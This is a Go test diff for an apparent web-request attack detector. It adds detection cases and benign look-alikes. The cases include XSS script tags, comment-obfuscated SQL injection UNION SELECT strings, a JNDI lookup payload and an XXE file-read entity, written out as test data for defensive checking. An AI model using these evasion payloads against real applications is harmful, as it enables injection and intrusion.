@@ -119,6 +119,14 @@ func TestDetectAttacks(t *testing.T) {
 		{"xxe.external_entity", LocationBody, `<?xml version="1.0"?><!DOCTYPE x [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><x>&xxe;</x>`},
 		{"scanner.user_agent", LocationHeader, "sqlmap/1.7.2#stable (https://sqlmap.org)"},
 		{"scanner.user_agent", LocationHeader, "Mozilla/5.0 (compatible; Nuclei - Open-source project)"},
+		{"xss.script_tag", LocationForm, "/*<script>alert(1)</script>*/"},
+		{"xss.script_tag", LocationQuery, "/*<script>alert(1)</script>*/"},
+		{"xss.script_tag", LocationForm, "/* unclosed <script>alert(1)"},
+		{"sqli.union_select", LocationForm, "/*!50000 UNION*/ SELECT 1"},
+		{"sqli.union_select", LocationForm, "1 UNION/*x*/SELECT 1"},
+		{"sqli.union_select", LocationForm, "/* a /* 1 UNION SELECT 2 */"},
+		{"sqli.union_select", LocationForm, "/*x*/ 1 /*!UNION*//**/SELECT 2"},
+		{"jndi.lookup", LocationForm, "/*${jndi:ldap://x/a}*/"},
 		{"sqli.union_select", LocationCookie, "pref=1%20union%20select%20password%20from%20users"},
 	}
 	for _, c := range cases {
@@ -169,12 +177,36 @@ func TestBenignLookAlikes(t *testing.T) {
 		{LocationForm, "5 * 3 = 15"},
 		{LocationForm, "my password is hunter2; dont tell"},
 		{LocationForm, "javascript is fun: alerts are annoying"},
+		{LocationForm, "/* TODO: select a plan */"},
+		{LocationForm, "font-family: 'Arial'; /* #333 */"},
+		{LocationForm, "run(); /* sleep 5 seconds */"},
+		{LocationForm, "/* header styles */ .nav > a { color: red; }"},
+		{LocationForm, "/* don't change: used by the menu */ const a = b || c;"},
+		{LocationForm, "a { width: 10px; /* or 20px = wide */ }"},
+		{LocationForm, "/**/ nothing /* */"},
 		{LocationForm, "Use the cat command to print files"},
 	}
 	for _, c := range benign {
 		if got := hitsFor(t, a, c.loc, c.value); len(got) > 0 {
 			t.Errorf("benign %s %q: got %v", c.loc, c.value, got)
 		}
+	}
+}
+
+func TestDeepJSON(t *testing.T) {
+	a := New(Config{})
+	for _, depth := range []int{40, 500, 2000} {
+		doc := strings.Repeat(`{"a":[`, depth/2) + `"<script>alert(1)</script>"` + strings.Repeat(`]}`, depth/2)
+		if got := hitsFor(t, a, LocationJSON, doc); !slices.Contains(got, "xss.script_tag") {
+			t.Errorf("depth %d: %v", depth, got)
+		}
+	}
+	// Key paths are copied for every value: long ones must not multiply the size of the body.
+	r := a.Begin("POST", "/t", netip.Addr{})
+	defer r.Release()
+	r.InspectBody("application/json", []byte(`{"`+strings.Repeat("k", 30000)+`":[`+strings.Repeat(`"a b",`, 5000)+`""]}`))
+	if len(r.inputs) != 5000 || len(r.arena) > 2<<20 {
+		t.Errorf("inputs %d, arena %d", len(r.inputs), len(r.arena))
 	}
 }
 
